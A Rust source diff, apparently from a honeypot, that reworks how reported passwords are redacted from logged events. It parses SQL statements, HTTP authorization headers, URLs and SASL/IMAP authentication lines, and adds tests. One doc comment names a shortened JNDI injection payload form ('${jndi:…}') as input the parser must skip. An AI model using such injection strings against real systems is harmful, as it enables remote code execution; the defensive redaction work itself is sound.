@@ -1,27 +1,41 @@
-//! A password leaves a decoy in a credential event only, where it is sealed. The engines cut
-//! their own password lines and statements; whatever else a service copies from client text
-//! goes through this module.
+//! **Only bytes that a credential event of the same session reports are cut, and nothing
+//! else is.** A password that could not be reported (a line cut short, a value that is not
+//! base64, a statement past a limit) stays in the events as it was sent: it is evidence, and
+//! cutting it would lose it. The rule holds by construction: every function here that cuts a
+//! password takes [`Reported`] (or a type built from credential events) as its input, and
+//! [`Reported`] is filled by the emitter from the credential events themselves
+//! (`Emitter::event`), never from a guess. A password is cut where it was read: the rest of
+//! a statement, a header or a line stays readable.
 //!
-//! * [`cut_chars`], [`cut_bytes`], [`cut_hex`]: a length limit never keeps the start of a
-//!   persona password. [`trim_cut`] does the same for text an engine has already cut.
 //! * [`Written`]: the passwords a SQL statement writes, cut from the statement and from texts
 //!   taken from it (targets, file names, object names).
-//! * [`Presented`]: the passwords one request presented, cut from its other fields.
+//! * [`Presented`]: the passwords one HTTP request presented, cut from its other fields, and
+//!   [`url_passwords`], those of its URLs.
 //! * [`auth_lines`] and [`Held`]: the authentication lines of a line protocol, cut from
 //!   anomaly excerpts.
 //!
-//! Persona passwords written out in full are also cut from every event by the emitter
-//! (`Emitter::with_redactor`).
+//! One rule is older and apart: the decoy's own persona passwords (the ones it accepts) are
+//! cut from every event, wherever they appear (`Emitter::with_redactor`), and
+//! [`cut_chars`], [`cut_bytes`], [`cut_hex`] and [`trim_cut`] keep a length limit from
+//! leaving the start of one.
 
 use std::borrow::Cow;
+use std::collections::VecDeque;
+use std::ops::Range;
 
-use parking_lot::RwLock;
+use base64::Engine as _;
+use base64::engine::general_purpose::{STANDARD, STANDARD_NO_PAD};
+use parking_lot::{Mutex, RwLock};
 use rsh_base::{CapturedCredential, CapturedSecret};
-use rsh_proto_mysql::secrets::{self, Found, Secret};
+use rsh_core::event::SecretField;
+use rsh_proto_mysql::secrets::{self, Found, Reports, Secret};
 use rsh_proto_mysql::sqltok::{Dialect, Token, TokenKind, tokenize};
 use serde_json::Value;
 
 use super::auth::REDACTED;
+
+/// Most reported passwords one session remembers.
+const MAX_REPORTED: usize = 1024;
 
 /// Most persona passwords remembered for the length cuts.
 const MAX_PASSWORDS: usize = 4096;
@@ -40,8 +54,118 @@ pub(crate) fn register(password: &str) {
         return;
     }
     let mut all = PASSWORDS.write();
-    if all.len() < MAX_PASSWORDS && !all.iter().any(|p| p.as_ref() == password) {
-        all.push(password.into());
+    // As it is, and as Windows protocols send it: an excerpt may show either in hexadecimal.
+    for form in [password.to_vec(), utf16le(password)] {
+        if all.len() < MAX_PASSWORDS && !all.iter().any(|p| p.as_ref() == form.as_slice()) {
+            all.push(form.into());
+        }
+    }
+}
+
+/// `password` in UTF-16LE (as it is, when it is not UTF-8).
+fn utf16le(password: &[u8]) -> Vec<u8> {
+    std::str::from_utf8(password).map_or_else(
+        |_| password.to_vec(),
+        |p| p.encode_utf16().flat_map(u16::to_le_bytes).collect(),
+    )
+}
+
+// ---------------------------------------------------------------------------------------------
+// What credential events report
+// ---------------------------------------------------------------------------------------------
+
+/// The passwords the credential events of one session report: the only ones that are cut out
+/// of its other events. Each is counted, so that an event that is dropped before it is
+/// published takes back only its own.
+#[derive(Debug, Default)]
+pub struct Reported(Mutex<VecDeque<(Box<[u8]>, u32)>>);
+
+/// The bytes of a secret that other events could repeat.
+fn secret_bytes(secret: &CapturedSecret) -> Option<&[u8]> {
+    let bytes = match secret {
+        CapturedSecret::Plaintext { password } => password.as_bytes(),
+        CapturedSecret::PlaintextBytes { password } => password,
+        CapturedSecret::Hash { value, .. } => value.as_bytes(),
+        CapturedSecret::ChallengeResponse { response, .. } => response,
+        _ => return None,
+    };
+    (!bytes.is_empty()).then_some(bytes)
+}
+
+/// The secret `event` reports, when it is a credential event that holds one in clear.
+pub(crate) fn reported_by(event: &rsh_core::Event) -> Option<&CapturedSecret> {
+    match &event.rshoney.credential.as_ref()?.secret {
+        Some(SecretField::Clear { value }) => Some(value),
+        _ => None,
+    }
+}
+
+impl Reported {
+    /// A credential event of the session reports `secret`.
+    pub(crate) fn note(&self, secret: &CapturedSecret) {
+        let Some(bytes) = secret_bytes(secret) else {
+            return;
+        };
+        let mut all = self.0.lock();
+        if let Some(entry) = all.iter_mut().find(|(p, _)| p.as_ref() == bytes) {
+            entry.1 = entry.1.saturating_add(1);
+            return;
+        }
+        if all.len() >= MAX_REPORTED {
+            all.pop_front();
+        }
+        all.push_back((bytes.into(), 1));
+    }
+
+    /// Whether a credential event of the session reports `secret`.
+    pub fn holds(&self, secret: &CapturedSecret) -> bool {
+        secret_bytes(secret).is_some_and(|b| self.reports(b))
+    }
+
+    /// The credential event that reported `secret` was dropped.
+    pub(crate) fn withdraw(&self, secret: &CapturedSecret) {
+        let Some(bytes) = secret_bytes(secret) else {
+            return;
+        };
+        let mut all = self.0.lock();
+        if let Some(i) = all.iter().position(|(p, _)| p.as_ref() == bytes)
+            && let Some(entry) = all.get_mut(i)
+        {
+            entry.1 = entry.1.saturating_sub(1);
+            if entry.1 == 0 {
+                all.remove(i);
+            }
+        }
+    }
+}
+
+/// Shortest password looked for anywhere in bytes of unknown layout: a shorter one would cut
+/// bytes that have nothing to do with it.
+const ANYWHERE: usize = 4;
+
+impl Reported {
+    /// `raw` with every reported password of [`ANYWHERE`] bytes or more cut, as it is or in
+    /// UTF-16LE: for bytes whose layout is not known (the excerpt of a binary protocol).
+    pub fn cut_anywhere<'a>(&self, raw: &'a [u8]) -> Cow<'a, [u8]> {
+        let mut out = Cow::Borrowed(raw);
+        for (password, _) in self.0.lock().iter().filter(|(p, _)| p.len() >= ANYWHERE) {
+            for form in [password.to_vec(), utf16le(password)] {
+                if out.windows(form.len()).any(|w| w == form.as_slice()) {
+                    out = Cow::Owned(replace(&out, &form, REDACTED.as_bytes()));
+                }
+            }
+        }
+        out
+    }
+}
+
+impl Reports for Reported {
+    fn reports(&self, password: &[u8]) -> bool {
+        self.0.lock().iter().any(|(p, _)| p.as_ref() == password)
+    }
+
+    fn begins(&self, start: &[u8]) -> bool {
+        !start.is_empty() && self.0.lock().iter().any(|(p, _)| p.starts_with(start))
     }
 }
 
@@ -280,21 +404,22 @@ impl Written {
         if !value.is_empty() {
             self.push(Secret {
                 span: 0..0,
+                // A place is found again in each text the password is cut from.
+                at: Vec::new(),
                 literal: value.to_owned(),
                 value: value.as_bytes().to_vec(),
                 scheme: None,
                 account: None,
                 param: None,
+                variable: None,
             });
         }
     }
 
     fn push(&mut self, secret: Secret) {
-        let known = self
-            .found
-            .secrets
-            .iter()
-            .any(|s| s.value == secret.value && s.account == secret.account);
+        let known = self.found.secrets.iter().any(|s| {
+            s.value == secret.value && s.account == secret.account && s.variable == secret.variable
+        });
         if !known && self.found.secrets.len() < MAX_WRITTEN {
             self.found.secrets.push(secret);
         }
@@ -313,8 +438,30 @@ impl Written {
         &self.found.secrets
     }
 
-    /// The statement itself (or the same text normalised or cut), without its passwords.
-    pub fn statement<'a>(&self, text: &'a str) -> Cow<'a, str> {
+    /// Gives the variables that stand for a password (`… password=@p`) their values:
+    /// `lookup` returns the value of the parameter `name`. A variable without one is left
+    /// out, unless its name is what was written.
+    pub fn resolve_variables(&mut self, lookup: impl Fn(&str) -> Option<String>) {
+        for mut secret in std::mem::take(&mut self.found.secrets) {
+            if let Some(name) = &secret.variable {
+                match lookup(name) {
+                    Some(value) => {
+                        secret.value = value.into_bytes();
+                        // Its place in the text is that of the name, which is no secret.
+                        secret.at = Vec::new();
+                        secret.variable = None;
+                    }
+                    None if secret.value.is_empty() => continue,
+                    None => {}
+                }
+            }
+            self.push(secret);
+        }
+    }
+
+    /// The statement itself (or the same text normalised or cut), with the reported
+    /// passwords cut where it writes them.
+    pub fn statement<'a>(&self, text: &'a str, reported: &Reported) -> Cow<'a, str> {
         if self.found.is_empty() {
             return Cow::Borrowed(text);
         }
@@ -325,27 +472,28 @@ impl Written {
             self.transact_sql,
             self.max_tokens,
         );
-        let mut out = if own.is_empty() {
-            text.as_bytes().to_vec()
+        let cut = own.redact(text.as_bytes(), reported);
+        if cut == text.as_bytes() {
+            Cow::Borrowed(text)
         } else {
-            own.redact(text.as_bytes())
-        };
-        // What the copy no longer shows as a password.
-        for s in &self.found.secrets {
-            for form in [s.literal.as_bytes(), s.value.as_slice()] {
-                if form.len() >= 4 && out.windows(form.len()).any(|w| w == form) {
-                    out = replace(&out, form, secrets::REDACTED.as_bytes());
-                }
-            }
+            Cow::Owned(String::from_utf8_lossy(&cut).into_owned())
         }
-        Cow::Owned(String::from_utf8_lossy(&out).into_owned())
     }
 
-    /// A text taken from the statement (a target, a file name), without its passwords.
-    pub fn value<'a>(&self, value: &'a str) -> Cow<'a, str> {
-        match self.found.cut_value(value, &self.dialect, self.max_tokens) {
-            Some(cut) => Cow::Owned(cut),
-            None => Cow::Borrowed(value),
+    /// A text taken from the statement (a target, a file name), with the reported passwords
+    /// cut where it holds them.
+    pub fn value<'a>(&self, value: &'a str, reported: &Reported) -> Cow<'a, str> {
+        if self.is_password(value) && reported.reports(value.as_bytes()) {
+            return Cow::Borrowed(secrets::REDACTED);
+        }
+        let shown = self.statement(value, reported);
+        // The text may also be a connection string, a URL or a command line.
+        let cut =
+            secrets::connection_passwords(shown.as_bytes()).redact(shown.as_bytes(), reported);
+        if cut == shown.as_bytes() {
+            shown
+        } else {
+            Cow::Owned(String::from_utf8_lossy(&cut).into_owned())
         }
     }
 }
@@ -358,29 +506,72 @@ fn find_written(text: &[u8], dialect: &Dialect, tsql: bool, max_tokens: usize) -
     found
 }
 
-/// The forms of Transact-SQL the shared rules do not know: `SECRET = '…'` and the positional
-/// password arguments of [`PROCEDURES`].
+/// The secret a string token holds: its content is between the quotes.
+fn literal_secret(statement: &[u8], at: &Token, account: Option<String>) -> Secret {
+    let s = statement.get(at.span.clone()).unwrap_or_default();
+    let open = s
+        .iter()
+        .position(|&b| b == b'\'' || b == b'"')
+        .map_or(0, |p| p + 1);
+    let close = usize::from(s.len() > open && matches!(s.last(), Some(b'\'' | b'"')));
+    let content = at.span.start + open..at.span.end - close;
+    Secret {
+        span: at.span.clone(),
+        at: vec![content],
+        literal: at.value.clone(),
+        value: at.value.clone().into_bytes(),
+        scheme: None,
+        account,
+        param: None,
+        variable: None,
+    }
+}
+
+/// The names declared by the second argument of `sp_executesql` (`@a int, @b nvarchar(9)`).
+pub(crate) fn declared(declaration: &str) -> impl Iterator<Item = &str> {
+    declaration
+        .split(',')
+        .filter_map(|d| d.split_whitespace().next())
+        .filter(|w| w.starts_with('@'))
+}
+
+/// The forms of Transact-SQL the shared rules do not know: `SECRET = '…'`, the positional
+/// password arguments of [`PROCEDURES`], `OPENROWSET('…','server';'user';'password',…)` and
+/// the arguments of `sp_executesql` that stand for a password.
 fn transact_sql(statement: &[u8], max_tokens: usize, found: &mut Found) {
     let tokens = tokenize(statement, &TSQL, max_tokens).tokens;
     let t = tokens.as_slice();
-    let mut add = |at: &Token| {
-        if at.kind == TokenKind::String && !found.secrets.iter().any(|s| s.span == at.span) {
-            found.secrets.push(Secret {
-                span: at.span.clone(),
-                literal: at.value.clone(),
-                value: at.value.clone().into_bytes(),
-                scheme: None,
-                account: None,
-                param: None,
-            });
+    let mut add = |secret: Secret| {
+        if !found
+            .secrets
+            .iter()
+            .any(|s| s.span == secret.span && s.variable.is_none())
+        {
+            found.secrets.push(secret);
         }
     };
+    let string = |k: usize| t.get(k).filter(|p| p.kind == TokenKind::String);
+    let punct = |k: usize, c: &str| t.get(k).is_some_and(|p| p.value == c);
     for (i, tok) in t.iter().enumerate() {
         if tok.is_word("secret")
-            && t.get(i + 1).is_some_and(|p| p.value == "=")
-            && let Some(v) = t.get(i + 2)
+            && punct(i + 1, "=")
+            && let Some(v) = string(i + 2)
         {
-            add(v);
+            add(literal_secret(statement, v, None));
+        }
+        // `OPENROWSET('provider', 'server';'user';'password', …)`.
+        if tok.is_word("openrowset")
+            && punct(i + 1, "(")
+            && punct(i + 3, ",")
+            && punct(i + 5, ";")
+            && punct(i + 7, ";")
+            && let (Some(user), Some(password)) = (string(i + 6), string(i + 8))
+        {
+            add(literal_secret(
+                statement,
+                password,
+                Some(user.value.clone()),
+            ));
         }
         if tok.kind != TokenKind::Word || !PROCEDURES.iter().any(|(p, ..)| tok.value == *p) {
             continue;
@@ -389,7 +580,7 @@ fn transact_sql(statement: &[u8], max_tokens: usize, found: &mut Found) {
         let mut position = 0;
         let mut name = String::new();
         for (k, arg) in t.iter().enumerate().skip(i + 1) {
-            let named = t.get(k + 1).is_some_and(|p| p.value == "=");
+            let named = punct(k + 1, "=");
             if arg.is_punct(";") {
                 break;
             } else if arg.is_punct(",") {
@@ -397,22 +588,105 @@ fn transact_sql(statement: &[u8], max_tokens: usize, found: &mut Found) {
                 name.clear();
             } else if arg.kind == TokenKind::Variable && named {
                 name.clone_from(&arg.value);
-            } else if password_argument(&tok.value, &name, position) {
-                add(arg);
+            } else if arg.kind == TokenKind::String
+                && password_argument(&tok.value, &name, position)
+            {
+                add(literal_secret(statement, arg, None));
             }
         }
     }
+    parameters(statement, t, found);
     found.secrets.sort_by_key(|s| s.span.start);
+}
+
+/// `sp_executesql N'… password=@p', N'@p nvarchar(20)', @p = 'secret'`: the argument that
+/// is given for a variable standing for a password.
+fn parameters(statement: &[u8], t: &[Token], found: &mut Found) {
+    let variables: Vec<(String, Option<String>)> = found
+        .secrets
+        .iter()
+        .filter_map(|s| Some((s.variable.clone()?, s.account.clone())))
+        .collect();
+    if variables.is_empty() {
+        return;
+    }
+    for (i, procedure) in t.iter().enumerate() {
+        // `sp_executesql statement, declaration, values…` and
+        // `sp_prepexec handle, declaration, statement, values…`.
+        let first_value = if procedure.is_word("sp_executesql") {
+            2
+        } else if procedure.is_word("sp_prepexec") {
+            3
+        } else {
+            continue;
+        };
+        let arguments = arguments(t.get(i.saturating_add(1)..).unwrap_or_default());
+        let declaration = arguments.get(1).and_then(|(_, value)| *value);
+        for (variable, account) in &variables {
+            let value = arguments
+                .iter()
+                .find(|(name, _)| name.is_some_and(|n| n.eq_ignore_ascii_case(variable)))
+                .or_else(|| {
+                    let at = declared(&declaration?.value)
+                        .position(|n| n.eq_ignore_ascii_case(variable))?;
+                    arguments
+                        .get(at.saturating_add(first_value))
+                        .filter(|(name, _)| name.is_none())
+                })
+                .and_then(|(_, value)| *value);
+            if let Some(value) = value {
+                found
+                    .secrets
+                    .push(literal_secret(statement, value, account.clone()));
+            }
+        }
+    }
+}
+
+/// The arguments of a procedure call, apart at the commas outside parentheses: the name of
+/// each, when it has one, and its string literal.
+fn arguments(t: &[Token]) -> Vec<(Option<&str>, Option<&Token>)> {
+    let mut out = Vec::new();
+    let mut depth = 0u32;
+    let mut argument = 0;
+    let end = t.iter().position(|p| p.is_punct(";")).unwrap_or(t.len());
+    let t = t.get(..end).unwrap_or_default();
+    for (k, token) in t.iter().enumerate() {
+        if token.is_punct("(") {
+            depth = depth.saturating_add(1);
+        } else if token.is_punct(")") {
+            depth = depth.saturating_sub(1);
+        }
+        let comma = depth == 0 && token.is_punct(",");
+        if !comma && k.saturating_add(1) < t.len() {
+            continue;
+        }
+        let mut words = t
+            .get(argument..k.saturating_add(usize::from(!comma)))
+            .unwrap_or_default();
+        let name = match words {
+            [name, equals, rest @ ..]
+                if name.kind == TokenKind::Variable && equals.value == "=" =>
+            {
+                words = rest;
+                Some(name.value.as_str())
+            }
+            _ => None,
+        };
+        out.push((name, words.iter().find(|p| p.kind == TokenKind::String)));
+        argument = k.saturating_add(1);
+    }
+    out
 }
 
 // ---------------------------------------------------------------------------------------------
 // Passwords a request presented
 // ---------------------------------------------------------------------------------------------
 
-/// The passwords one request presented. A copy of one in another field of the request is cut:
-/// a whole value, the value of a `name=value` pair, the credential of an authorization header.
-/// Parts of longer words are left alone, so that a password such as `admin` does not erase the
-/// path `/admin`.
+/// The passwords the credential events of one request report. A copy of one in another field
+/// of the request is cut: a whole value, the value of a `name=value` pair, the credential of
+/// an authorization header, the password of a URL. Parts of longer words are left alone, so
+/// that a password such as `admin` does not erase the path `/admin`.
 pub struct Presented {
     passwords: Vec<Vec<u8>>,
 }
@@ -433,6 +707,10 @@ impl Presented {
         Self { passwords }
     }
 
+    fn holds(&self, password: &[u8]) -> bool {
+        self.passwords.iter().any(|p| p == password)
+    }
+
     fn is_password(&self, v: &str) -> bool {
         self.passwords.iter().any(|p| {
             v.as_bytes() == p.as_slice()
@@ -441,20 +719,36 @@ impl Presented {
         })
     }
 
-    /// The value of the header `name` without the password it carries; `None` when it carries
-    /// none.
+    /// The value of the header `name` without the reported password it carries; `None` when
+    /// it carries none. A value that is not what it claims to be (`Basic` without base64)
+    /// is kept: it is evidence.
     pub fn header(&self, name: &str, value: &str) -> Option<String> {
         let name = name.trim().to_ascii_lowercase();
-        if name == "authorization" || name == "proxy-authorization" {
-            let (scheme, credential) = value.trim().split_once(' ')?;
-            let credential = credential.trim_start();
-            // Basic carries a password by definition; another scheme only when it was
-            // captured as one.
-            let carries = !credential.is_empty()
-                && (scheme.eq_ignore_ascii_case("basic") || self.is_password(credential));
-            return carries.then(|| format!("{scheme} {REDACTED}"));
+        if (name == "authorization" || name == "proxy-authorization")
+            && let Some(cut) = self.authorization(value)
+        {
+            return Some(cut);
         }
         self.text(value)
+    }
+
+    fn authorization(&self, value: &str) -> Option<String> {
+        let from_scheme = value.trim_start();
+        let (scheme, rest) = from_scheme.split_at(from_scheme.find([' ', '\t'])?);
+        let credential = rest.trim_start();
+        let start = value.len() - credential.len();
+        let credential = credential.trim_end();
+        let carries = if scheme.eq_ignore_ascii_case("basic") {
+            let decoded = STANDARD
+                .decode(credential)
+                .or_else(|_| STANDARD_NO_PAD.decode(credential))
+                .ok()?;
+            let at = decoded.iter().position(|&b| b == b':')?;
+            self.holds(decoded.get(at + 1..)?)
+        } else {
+            self.is_password(credential)
+        };
+        carries.then(|| format!("{}{REDACTED}", value.get(..start).unwrap_or_default()))
     }
 
     /// [`Presented::text`] on every string of `v`.
@@ -498,23 +792,51 @@ impl Presented {
             }
             out.push_str(end);
         }
-        let without_userinfo = url_userinfo(&out);
-        hit |= without_userinfo.is_some();
-        hit.then(|| without_userinfo.unwrap_or(out))
+        // The passwords of URLs, from the last so that the places before stay right.
+        for (at, _) in url_passwords(&out).into_iter().rev() {
+            if out.get(at.clone()).is_some_and(|p| self.is_password(p)) {
+                out.replace_range(at, REDACTED);
+                hit = true;
+            }
+        }
+        hit.then_some(out)
     }
 }
 
-/// `text` with the password of a URL's `user:password@` cut; `None` when it has none.
-pub fn url_userinfo(text: &str) -> Option<String> {
-    let (scheme, rest) = text.split_once("://")?;
-    let end = rest
-        .find(|c: char| c == '/' || c == '?' || c == '#' || c.is_ascii_whitespace())
-        .unwrap_or(rest.len());
-    let (authority, tail) = rest.split_at(end);
-    let (info, host) = authority.rsplit_once('@')?;
-    let (user, password) = info.split_once(':')?;
-    (!password.is_empty() && password != REDACTED)
-        .then(|| format!("{scheme}://{user}:{REDACTED}@{host}{tail}"))
+/// Most URL passwords read from one text.
+const MAX_URL_PASSWORDS: usize = 8;
+
+/// The passwords of the `scheme://user:password@host` URLs of `text`: where each stands, and
+/// its user. Only what RFC 3986 allows as user information is read as such, so that a payload
+/// (`${jndi:…}`) is not taken for a password.
+pub fn url_passwords(text: &str) -> Vec<(Range<usize>, Option<String>)> {
+    let mut out = Vec::new();
+    for (i, _) in text.match_indices("://") {
+        if out.len() >= MAX_URL_PASSWORDS {
+            break;
+        }
+        let from = i + 3;
+        let rest = text.get(from..).unwrap_or_default();
+        let end = rest
+            .find(|c: char| matches!(c, '/' | '?' | '#') || c.is_ascii_whitespace())
+            .unwrap_or(rest.len());
+        let Some((info, _)) = rest.get(..end).and_then(|a| a.rsplit_once('@')) else {
+            continue;
+        };
+        let allowed = info
+            .bytes()
+            .all(|b| b.is_ascii_alphanumeric() || b"-._~%!$&'()*+,;=:".contains(&b));
+        let Some((user, password)) = info.split_once(':').filter(|_| allowed) else {
+            continue;
+        };
+        if !password.is_empty() {
+            out.push((
+                from + user.len() + 1..from + info.len(),
+                (!user.is_empty()).then(|| user.to_owned()),
+            ));
+        }
+    }
+    out
 }
 
 /// `%XX` decoded (and `+` as a space in a form).
@@ -557,10 +879,53 @@ pub fn is_auth_verb(verb: &str) -> bool {
     .any(|v| verb.eq_ignore_ascii_case(v))
 }
 
-/// `excerpt` of a line protocol's input with the arguments of authentication lines cut, and
-/// every line after one (SASL responses, IMAP literals); `None` when it has none.
-pub fn auth_lines(excerpt: &[u8]) -> Option<Vec<u8>> {
+/// Shortest start of a password looked for where an excerpt ends, and shortest excerpt that
+/// an engine may have cut.
+const CUT_PASSWORD: usize = 4;
+const CUT_EXCERPT: usize = 64;
+
+/// Where the reported password of the word `word` of an authentication line is, inside it.
+/// The word may be the password itself, a quoted string, or a SASL response in base64.
+fn password_in(word: &[u8], reported: &Reported) -> Option<Range<usize>> {
+    if reported.reports(word) {
+        return Some(0..word.len());
+    }
+    if let [b'"', inner @ .., b'"'] = word {
+        let mut plain = Vec::with_capacity(inner.len());
+        let mut escaped = false;
+        for &b in inner {
+            if b == b'\\' && !escaped {
+                escaped = true;
+            } else {
+                escaped = false;
+                plain.push(b);
+            }
+        }
+        return reported.reports(&plain).then(|| 1..word.len() - 1);
+    }
+    let decoded = STANDARD
+        .decode(word)
+        .or_else(|_| STANDARD_NO_PAD.decode(word))
+        .ok()?;
+    // The response itself, a field of `PLAIN` or `XOAUTH2`, or the digest after a user name.
+    let holds = reported.reports(&decoded)
+        || decoded
+            .split(|&b| b == 0 || b == 1)
+            .any(|field| reported.reports(field.strip_prefix(b"auth=Bearer ").unwrap_or(field)))
+        || decoded
+            .rsplit(|&b| b == b' ')
+            .next()
+            .is_some_and(|last| reported.reports(last));
+    holds.then_some(0..word.len())
+}
+
+/// `excerpt` of a line protocol's input with the reported passwords of its authentication
+/// lines cut; `None` when nothing is. The lines after an authentication line (SASL
+/// responses, IMAP literals) belong to it; with `in_auth`, the excerpt is one of them.
+pub fn auth_lines(excerpt: &[u8], in_auth: bool, reported: &Reported) -> Option<Vec<u8>> {
     let mut at = 0;
+    let mut authenticating = in_auth;
+    let mut cuts: Vec<Range<usize>> = Vec::new();
     for line in excerpt.split_inclusive(|&b| b == b'\n') {
         let start = at;
         at += line.len();
@@ -569,15 +934,15 @@ pub fn auth_lines(excerpt: &[u8]) -> Option<Vec<u8>> {
             .rposition(|&b| !matches!(b, b'\r' | b'\n'))
             .map_or(0, |p| p + 1);
         let text = line.get(..text_end).unwrap_or_default();
-        // Words with their end positions; bytes such as Telnet commands may come first.
-        let mut words = Vec::new();
+        // Words with their places; bytes such as Telnet commands may come first.
+        let mut words: Vec<Range<usize>> = Vec::new();
         let mut from = None;
         for (i, &b) in text.iter().chain([&b' ']).enumerate() {
             if b.is_ascii_graphic() {
                 from.get_or_insert(i);
             } else if let Some(f) = from.take() {
-                words.push((text.get(f..i).unwrap_or_default(), i));
-                if words.len() == 3 {
+                words.push(f..i);
+                if words.len() >= 16 {
                     break;
                 }
             }
@@ -585,78 +950,140 @@ pub fn auth_lines(excerpt: &[u8]) -> Option<Vec<u8>> {
         let is = |k: usize, v: &[&str]| {
             words
                 .get(k)
-                .is_some_and(|(w, _)| v.iter().any(|v| w.eq_ignore_ascii_case(v.as_bytes())))
+                .and_then(|w| text.get(w.clone()))
+                .is_some_and(|w| v.iter().any(|v| w.eq_ignore_ascii_case(v.as_bytes())))
         };
-        // The number of words kept: the verb and a mechanism name, after an IMAP tag.
-        let tagged = words.len() == 3;
-        let keep = if is(0, &["PASS", "ACCT", "APOP", "LOGIN"]) {
-            1
-        } else if is(0, &["AUTH", "XAUTH", "AUTHENTICATE"]) || (tagged && is(1, &["LOGIN"])) {
-            2
-        } else if tagged && is(1, &["AUTHENTICATE"]) {
-            3
+        // Where the arguments of the line begin: after the verb, after an IMAP tag.
+        let arguments = if is(
+            0,
+            &[
+                "PASS",
+                "ACCT",
+                "APOP",
+                "LOGIN",
+                "AUTH",
+                "XAUTH",
+                "AUTHENTICATE",
+            ],
+        ) {
+            Some(1)
+        } else if words.len() > 1 && is(1, &["LOGIN", "AUTHENTICATE"]) {
+            Some(2)
         } else {
-            continue;
+            None
         };
-        let kept = words.get(keep.min(words.len()).saturating_sub(1));
-        let kept_end = kept.map_or(text_end, |w| w.1);
-        // Nothing to hide after the verb: look at the next line.
-        if kept_end >= text_end && at >= excerpt.len() {
-            continue;
+        // Candidates: all the rest of the line (a password may hold spaces), then each word.
+        let mut candidates: Vec<Range<usize>> = Vec::new();
+        if let Some(first) = arguments {
+            authenticating = true;
+            if let Some(verb) = words.get(first - 1) {
+                candidates.push((verb.end + 1).min(text_end)..text_end);
+            }
+            if let Some(word) = words.get(first) {
+                candidates.push(word.start..text_end);
+                candidates.extend(words.iter().skip(first).cloned());
+            }
+        } else if authenticating {
+            candidates.push(0..text_end);
+            candidates.extend(words.iter().cloned());
         }
-        let mut out = excerpt.get(..start + kept_end).unwrap_or_default().to_vec();
-        if kept_end < text_end {
-            out.push(b' ');
-            out.extend_from_slice(REDACTED.as_bytes());
+        for place in candidates {
+            let Some(word) = text.get(place.clone()).filter(|w| !w.is_empty()) else {
+                continue;
+            };
+            let (from, to) = (start + place.start, start + place.end);
+            let found = password_in(word, reported)
+                .map(|r| from + r.start..from + r.end)
+                // A password the engine cut off where the excerpt ends.
+                .or_else(|| {
+                    (to == excerpt.len()
+                        && excerpt.len() >= CUT_EXCERPT
+                        && word.len() >= CUT_PASSWORD
+                        && reported.begins(word))
+                    .then_some(from..to)
+                });
+            if let Some(found) = found
+                && !cuts
+                    .iter()
+                    .any(|c| c.start < found.end && found.start < c.end)
+            {
+                cuts.push(found);
+            }
         }
-        out.extend_from_slice(line.get(text_end..).unwrap_or_default());
-        if at < excerpt.len() {
-            out.extend_from_slice(REDACTED.as_bytes());
-        }
-        return (out != excerpt).then_some(out);
     }
-    None
+    if cuts.is_empty() {
+        return None;
+    }
+    cuts.sort_by_key(|c| c.start);
+    let mut out = Vec::with_capacity(excerpt.len());
+    let mut done = 0;
+    for cut in cuts {
+        out.extend_from_slice(excerpt.get(done..cut.start).unwrap_or_default());
+        out.extend_from_slice(REDACTED.as_bytes());
+        done = cut.end;
+    }
+    out.extend_from_slice(excerpt.get(done..).unwrap_or_default());
+    Some(out)
 }
 
 /// Most anomaly events held until their command is known.
-const MAX_HELD: usize = 32;
+const MAX_HELD: usize = 64;
+/// Most bytes of an excerpt kept to be cut later.
+const MAX_HELD_EXCERPT: usize = 16 * 1024;
 
 /// The anomaly events of the command being read, held until the engine reports the command:
-/// only then is it known whether their excerpts are part of an authentication.
+/// only then are the command's credentials reported, and what to cut from their excerpts
+/// known.
 #[derive(Debug, Default)]
-pub struct Held(Vec<rsh_core::Event>);
+pub struct Held(Vec<(rsh_core::Event, Option<Vec<u8>>)>);
 
 impl Held {
-    /// Holds `event`. Past [`MAX_HELD`], its excerpt is dropped and it is returned to be
-    /// published at once.
+    /// Holds `event`, whose excerpt is that of `raw`. Past [`MAX_HELD`] it is returned, to
+    /// be published at once.
     #[must_use]
-    pub fn hold(&mut self, mut event: rsh_core::Event) -> Option<rsh_core::Event> {
+    pub fn hold(
+        &mut self,
+        mut event: rsh_core::Event,
+        raw: Option<&[u8]>,
+        reported: &Reported,
+    ) -> Option<rsh_core::Event> {
+        let raw = raw.map(|r| r.get(..r.len().min(MAX_HELD_EXCERPT)).unwrap_or(r));
         if self.0.len() < MAX_HELD {
-            self.0.push(event);
+            self.0.push((event, raw.map(<[u8]>::to_vec)));
             None
         } else {
-            hide_excerpt(&mut event);
+            cut_excerpt(&mut event, raw, false, reported);
             Some(event)
         }
     }
 
-    /// The events held, to publish before their command. `secret`: the command carried a
-    /// password, so no excerpt is kept.
+    /// The events held, to publish before their command: `in_auth`, the command was part of
+    /// an authentication.
     #[must_use]
-    pub fn release(&mut self, secret: bool) -> Vec<rsh_core::Event> {
-        let mut out = std::mem::take(&mut self.0);
-        if secret {
-            out.iter_mut().for_each(hide_excerpt);
-        }
-        out
+    pub fn release(&mut self, in_auth: bool, reported: &Reported) -> Vec<rsh_core::Event> {
+        std::mem::take(&mut self.0)
+            .into_iter()
+            .map(|(mut event, raw)| {
+                cut_excerpt(&mut event, raw.as_deref(), in_auth, reported);
+                event
+            })
+            .collect()
     }
 }
 
-fn hide_excerpt(event: &mut rsh_core::Event) {
-    if let Some(a) = event.rshoney.anomaly.as_mut()
+/// Cuts the reported passwords out of the excerpt of an anomaly event, made from `raw`.
+fn cut_excerpt(
+    event: &mut rsh_core::Event,
+    raw: Option<&[u8]>,
+    in_auth: bool,
+    reported: &Reported,
+) {
+    if let Some(cut) = raw.and_then(|raw| auth_lines(raw, in_auth, reported))
+        && let Some(a) = event.rshoney.anomaly.as_mut()
         && let Some(excerpt) = a.extra.get_mut("excerpt")
     {
-        *excerpt = Value::String(REDACTED.to_owned());
+        let length = excerpt.as_str().map_or(0, str::len).max(cut.len());
+        *excerpt = Value::String(super::text::lossy(&cut, length));
     }
 }
 
@@ -707,8 +1134,18 @@ mod tests {
         assert_eq!(v["b"], "Trim-Me-");
     }
 
+    /// A session that reports each of `passwords` in a credential event.
+    fn reports(passwords: &[&str]) -> Reported {
+        let reported = Reported::default();
+        for p in passwords {
+            reported.note(&plain(p).secret);
+        }
+        reported
+    }
+
     #[test]
     fn transact_sql_passwords() {
+        let reported = reports(&["Sup3r-pass", "Sup3r-pass2"]);
         for sql in [
             "CREATE LOGIN bob WITH PASSWORD = N'Sup3r-pass'",
             "ALTER LOGIN bob WITH PASSWORD='Sup3r-pass' OLD_PASSWORD='Sup3r-pass2'",
